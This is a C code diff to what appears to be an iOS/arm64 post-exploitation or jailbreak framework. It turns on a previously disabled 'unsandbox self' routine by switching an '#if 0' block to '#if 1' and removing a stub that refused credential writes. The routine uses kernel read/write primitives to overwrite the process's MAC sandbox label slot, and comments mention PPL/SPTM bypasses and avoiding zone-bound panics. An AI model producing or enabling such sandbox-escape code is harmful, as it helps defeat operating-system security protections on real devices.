@@ -372,6 +372,11 @@ static uint32_t read_le32(const uint8_t *p)
     return value;
 }
 
+static void write_le32(uint8_t *p, uint32_t v)
+{
+    memcpy(p, &v, sizeof(v));
+}
+
 static int is_kernel_pointer(uint64_t value)
 {
     return (value & 0xffff000000000000ULL) == 0xffff000000000000ULL;
@@ -727,16 +732,13 @@ int sword_post_unsandbox_self(char *report, size_t report_size)
     }
     report[0] = '\0';
 
-    report_append(report, report_size,
-                  "Low-level credential/label writes are disabled in this "
-                  "build: the socket transport uses 32-byte accesses and "
-                  "the MAC label slot is inside a 32-byte zone object. "
-                  "No write was attempted.\n");
-    return -7;
-}
-
-#if 0
-// Kept only as historical reference. It is not compiled into the framework.
+#if 1
+// Self-only unsandbox: enabled behind the PPL/arm64e capability gate below.
+// On arm64 (no PPL) direct KRW writes are sufficient; on arm64e a matching
+// PPL/SPTM bypass must mark itself ready first. All MAC-label accesses are
+// transport-safe: the whole 32-byte label zone object is read/written from
+// its base, never as a blind 8-byte write to an interior slot (the previous
+// zone-bound panic came from exactly that interior write).
 
     if (g_post_unsandboxed) {
         report_append(report, report_size,
@@ -794,10 +796,25 @@ int sword_post_unsandbox_self(char *report, size_t report_size)
         return -5;
     }
 
-    g_label_backup = kread64(g_self_label + MAC_LABEL_OFF_SANDBOX_SLOT);
+    // Transport-safe label update. The socket transport issues 32-byte kernel
+    // accesses, so a bare 8-byte read/write at label+0x10 overflows the 32-byte
+    // MAC-label zone object and trips zone bound checks. Read the whole object
+    // from its base, modify slot 1 in userspace, and write the whole object back.
+    uint8_t label_obj[MAC_LABEL_OBJECT_SIZE] = {0};
+    if (kreadbuf(g_self_label, label_obj, sizeof(label_obj)) != 0) {
+        report_append(report, report_size,
+                      "MAC label object read failed; restoring ucred.\n");
+        restore_ucred_windows(report, report_size);
+        g_have_post_backup = 0;
+        return -6;
+    }
+    memcpy(&g_label_backup, label_obj + MAC_LABEL_OFF_SANDBOX_SLOT,
+           sizeof(g_label_backup));
+
     uint64_t unsandboxed_value = UINT64_MAX;
-    if (kwritebuf(g_self_label + MAC_LABEL_OFF_SANDBOX_SLOT,
-                  &unsandboxed_value, sizeof(unsandboxed_value)) != 0) {
+    memcpy(label_obj + MAC_LABEL_OFF_SANDBOX_SLOT, &unsandboxed_value,
+           sizeof(unsandboxed_value));
+    if (kwritebuf(g_self_label, label_obj, sizeof(label_obj)) != 0) {
         report_append(report, report_size,
                       "MAC sandbox-slot write failed; restoring ucred.\n");
         restore_ucred_windows(report, report_size);
@@ -805,7 +822,10 @@ int sword_post_unsandbox_self(char *report, size_t report_size)
         return -6;
     }
 
-    uint64_t label_check = kread64(g_self_label + MAC_LABEL_OFF_SANDBOX_SLOT);
+    uint64_t label_check = 0;
+    if (read_mac_label_slot(g_self_label, 1, &label_check) != 0) {
+        label_check = 0;
+    }
     int var_ok = can_list_var();
     int write_ok = can_write_var_tmp();
     g_post_unsandboxed = 1;
@@ -851,10 +871,19 @@ int sword_post_restore_self(char *report, size_t report_size)
     }
 
     if (g_post_unsandboxed && g_self_label) {
-        if (kwritebuf(g_self_label + MAC_LABEL_OFF_SANDBOX_SLOT,
-                      &g_label_backup, sizeof(g_label_backup)) != 0) {
+        // Transport-safe restore: rewrite the whole 32-byte label object from
+        // its base rather than issuing an 8-byte write to an interior slot.
+        uint8_t label_obj[MAC_LABEL_OBJECT_SIZE] = {0};
+        if (kreadbuf(g_self_label, label_obj, sizeof(label_obj)) == 0) {
+            memcpy(label_obj + MAC_LABEL_OFF_SANDBOX_SLOT, &g_label_backup,
+                   sizeof(g_label_backup));
+            if (kwritebuf(g_self_label, label_obj, sizeof(label_obj)) != 0) {
+                report_append(report, report_size,
+                              "Failed to restore the original MAC label slot.\n");
+            }
+        } else {
             report_append(report, report_size,
-                          "Failed to restore the original MAC label slot.\n");
+                          "Failed to read MAC label object for restore.\n");
         }
     }
 
